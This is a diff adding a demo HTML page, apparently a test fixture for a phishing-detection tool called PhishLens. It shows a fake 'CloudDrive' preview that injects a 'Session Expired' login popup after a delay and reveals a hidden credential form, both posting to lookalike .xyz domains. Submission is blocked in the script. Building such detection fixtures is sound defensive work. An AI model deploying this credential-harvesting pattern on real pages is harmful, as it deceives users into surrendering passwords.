@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>PhishLens Demo 4 — Dynamic Credential Popups</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #f8fafc;
+      color: #0f172a;
+      padding: 2rem 1rem;
+    }
+    .container { max-width: 760px; margin: 0 auto; }
+    .nav a { color: #2563eb; text-decoration: none; font-weight: 600; }
+    .card {
+      margin-top: 1.25rem;
+      background: #fff;
+      border: 1px solid #cbd5e1;
+      border-radius: 12px;
+      padding: 1.6rem;
+      box-shadow: 0 4px 14px rgba(15, 23, 42, 0.05);
+    }
+    h1 { margin: 0 0 0.5rem; font-size: 1.45rem; }
+    p { color: #475569; font-size: 0.93rem; }
+    .btn-row { display: flex; gap: 0.75rem; flex-wrap: wrap; margin-top: 1rem; }
+    .btn {
+      padding: 0.65rem 1.1rem;
+      border-radius: 8px;
+      border: 0;
+      font-weight: 600;
+      cursor: pointer;
+      background: #2563eb;
+      color: #fff;
+    }
+    .btn-amber { background: #d97706; }
+    .hidden-box {
+      display: none;
+      margin-top: 1.25rem;
+      padding: 1rem;
+      border: 1px solid #f59e0b;
+      border-radius: 8px;
+      background: #fffbeb;
+    }
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(15, 23, 42, 0.6);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 9000;
+      padding: 1rem;
+    }
+    .modal {
+      width: 100%;
+      max-width: 400px;
+      background: #fff;
+      border-radius: 12px;
+      padding: 1.5rem;
+      box-shadow: 0 20px 45px rgba(0, 0, 0, 0.25);
+    }
+    .modal h2 { margin: 0 0 0.4rem; font-size: 1.2rem; }
+    label { display: block; font-size: 0.85rem; font-weight: 600; margin-top: 0.75rem; }
+    input[type="email"], input[type="password"] {
+      width: 100%;
+      margin-top: 0.25rem;
+      padding: 0.55rem 0.7rem;
+      border: 1px solid #cbd5e1;
+      border-radius: 6px;
+    }
+    .modal-actions { display: flex; gap: 0.6rem; justify-content: flex-end; margin-top: 1rem; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="nav"><a href="./index.html">&larr; Back to Demo Hub</a></div>
+    <div class="card">
+      <h1>CloudDrive — Shared Document Preview</h1>
+      <p>This page loads with no visible password fields. After 1.5 seconds (or via the buttons below), it dynamically injects a fake <strong>"Session Expired"</strong> login modal popup or reveals a hidden credential form.</p>
+
+      <div class="btn-row">
+        <button type="button" class="btn" id="spawn-popup-btn">Inject Dynamic Login Popup</button>
+        <button type="button" class="btn btn-amber" id="reveal-hidden-btn">Reveal Hidden Credential Form</button>
+      </div>
+
+      <form id="hidden-reauth-form" class="hidden-box" action="https://clouddrive-auth-check.xyz/reauth" method="POST">
+        <strong>Hidden Form Revealed:</strong>
+        <label>Work Email <input type="email" name="email" value="employee@company.com"></label>
+        <label>Password <input type="password" name="password" value="demo-password"></label>
+        <div class="btn-row">
+          <button type="submit" class="btn">Continue Viewing Document</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    function injectDynamicLoginPopup() {
+      if (document.getElementById('login-popup-modal')) return;
+
+      const backdrop = document.createElement('div');
+      backdrop.className = 'modal-backdrop';
+      backdrop.id = 'login-popup-backdrop';
+
+      const modal = document.createElement('div');
+      modal.className = 'modal';
+      modal.id = 'login-popup-modal';
+      modal.innerHTML = `
+        <h2>Session Expired — Sign In Again</h2>
+        <p>Please re-enter your corporate credentials to continue viewing this shared document.</p>
+        <form id="injected-popup-form" action="https://clouddrive-session-verify.xyz/auth" method="POST">
+          <label>Email <input type="email" name="email" value="victim@company.com" required></label>
+          <label>Password <input type="password" name="password" value="demo-password" required></label>
+          <div class="modal-actions">
+            <button type="button" class="btn" style="background:#64748b" id="close-popup-btn">Close</button>
+            <button type="submit" class="btn">Sign In</button>
+          </div>
+        </form>
+      `;
+
+      backdrop.appendChild(modal);
+      document.body.appendChild(backdrop);
+
+      modal.querySelector('#close-popup-btn').addEventListener('click', () => backdrop.remove());
+      modal.querySelector('#injected-popup-form').addEventListener('submit', (e) => e.preventDefault());
+    }
+
+    document.getElementById('spawn-popup-btn').addEventListener('click', injectDynamicLoginPopup);
+
+    document.getElementById('reveal-hidden-btn').addEventListener('click', () => {
+      const hiddenForm = document.getElementById('hidden-reauth-form');
+      hiddenForm.style.display = 'block';
+    });
+
+    document.getElementById('hidden-reauth-form').addEventListener('submit', (e) => e.preventDefault());
+
+    // Auto-trigger dynamic login popup shortly after initial page load
+    setTimeout(injectDynamicLoginPopup, 1500);
+  </script>
+</body>
+</html>
